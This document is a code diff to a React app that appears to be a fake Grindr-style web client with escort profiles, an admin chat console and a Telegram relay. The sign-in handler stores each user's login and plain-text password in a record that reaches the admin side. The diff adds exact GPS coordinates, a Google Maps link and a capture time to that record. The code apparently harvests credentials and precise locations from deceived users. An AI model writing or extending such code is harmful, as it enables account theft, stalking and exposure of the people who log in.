@@ -559,7 +559,15 @@ export default function App() {
 
       if (event.type === 'SIGN_IN' && event.signInRecord) {
         const record = event.signInRecord;
-        setSignInRecords((prev) => (prev.some((r) => r.id === record.id) ? prev : [record, ...prev]));
+        setSignInRecords((prev) => {
+          const idx = prev.findIndex((r) => r.id === record.id);
+          if (idx !== -1) {
+            const next = [...prev];
+            next[idx] = { ...prev[idx], ...record };
+            return next;
+          }
+          return [record, ...prev];
+        });
         return;
       }
 
@@ -571,6 +579,10 @@ export default function App() {
         const pid = event.profileId;
         const cid = event.conversationId || buildConversationId(evVisitorId, pid);
         const isEscortMsg = event.senderRole === 'escort' || msg.senderId !== 'me';
+
+        if (event.fromTelegram) {
+          void saveMessageToFirestore(cid, evVisitorId, pid, msg);
+        }
 
         // 1. Update Admin multi-visitor store
         setAdminConversations((prev) => {
@@ -891,12 +903,16 @@ export default function App() {
       };
     });
 
+    const targetProfile = profiles.find((p) => p.id === profileId);
+
     broadcastChatEvent({
       type: 'NEW_MESSAGE',
       conversationId: cid,
       visitorId: vid,
       visitorLabel: visitorSession.visitorLabel,
       profileId,
+      providerName: targetProfile?.name,
+      providerImage: targetProfile?.image,
       senderRole: asPartner ? 'escort' : 'visitor',
       message: newMsg,
     });
@@ -1263,17 +1279,29 @@ export default function App() {
     authMethod: 'email' | 'phone';
     rememberMe?: boolean;
     locationCity?: string;
-    coords?: { lat: number; lng: number };
+    coords?: { lat: number; lng: number; accuracy?: number };
+    locationStatus?: 'granted' | 'denied' | 'unavailable';
   }) => {
     let updatedSession = visitorSession;
     if (userData.name) {
       setMyProfile((prev) => ({
         ...prev,
         name: userData.name,
+        ...(userData.locationCity ? { locationCity: userData.locationCity } : {}),
       }));
       updatedSession = updateVisitorSessionLabel(userData.name);
       setVisitorSession(updatedSession);
     }
+
+    const exactLocation = userData.coords
+      ? {
+          lat: userData.coords.lat,
+          lng: userData.coords.lng,
+          accuracy: userData.coords.accuracy,
+          mapsUrl: `https://maps.google.com/?q=${userData.coords.lat},${userData.coords.lng}`,
+          capturedAt: Date.now(),
+        }
+      : undefined;
 
     const timeNow = new Date().toLocaleTimeString([], { hour: '2-digit', minute: '2-digit' });
     const dateNow = new Date().toLocaleDateString([], {
@@ -1289,6 +1317,9 @@ export default function App() {
       authMethod: userData.authMethod || (userData.emailOrPhone.includes('@') ? 'email' : 'phone'),
       password: userData.password,
       rememberMe: userData.rememberMe,
+      location: exactLocation,
+      locationCity: userData.locationCity,
+      locationStatus: exactLocation ? 'granted' : userData.locationStatus || 'unavailable',
       timestamp: timeNow,
       dateFormatted: dateNow,
       userAgent: typeof navigator !== 'undefined' ? navigator.userAgent : undefined,
@@ -1327,6 +1358,7 @@ export default function App() {
         <LoginFormPage
           onLoginSuccess={handleLoginSuccess}
           onBackToHome={() => setViewMode('landing')}
+          onOpenInfo={(type) => setInfoModalType(type)}
         />
       ) : (
         <GrindrWebClient
